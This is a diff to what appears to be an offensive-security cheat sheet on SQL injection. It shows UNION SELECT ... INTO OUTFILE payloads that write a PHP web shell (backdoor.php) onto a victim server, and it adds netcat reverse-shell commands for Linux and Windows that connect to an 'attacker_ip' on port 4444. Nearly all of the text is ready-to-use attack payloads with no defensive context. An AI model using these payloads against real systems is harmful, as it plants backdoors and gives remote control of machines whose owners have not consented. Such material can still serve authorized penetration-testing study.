@@ -43,3 +43,8 @@ To load file
 To create file using outfile
 * `http://victim-ip/comment.php?id=738 union all select 1,2,3,4,"<?php echo shell_exec($_GET['cmd']);?>",6 into OUTFILE 'c:/xampp/htdocs/backdoor.php'`
 * To put behind vulnerable param: `' union all select "<?php echo shell_exec($_GET['cmd']);?>" into OUTFILE '/var/www/backdoor.php' #`
+
+Sample payload for "cmd"
+* Linux victim to execute reverse shell: `nc -nv attacker_ip 4444 -e /bin/bash`
+* Windows victim to execute reverse shell: `nc.exe -nv attacker_ip 4444 -e cmd.exe`
+
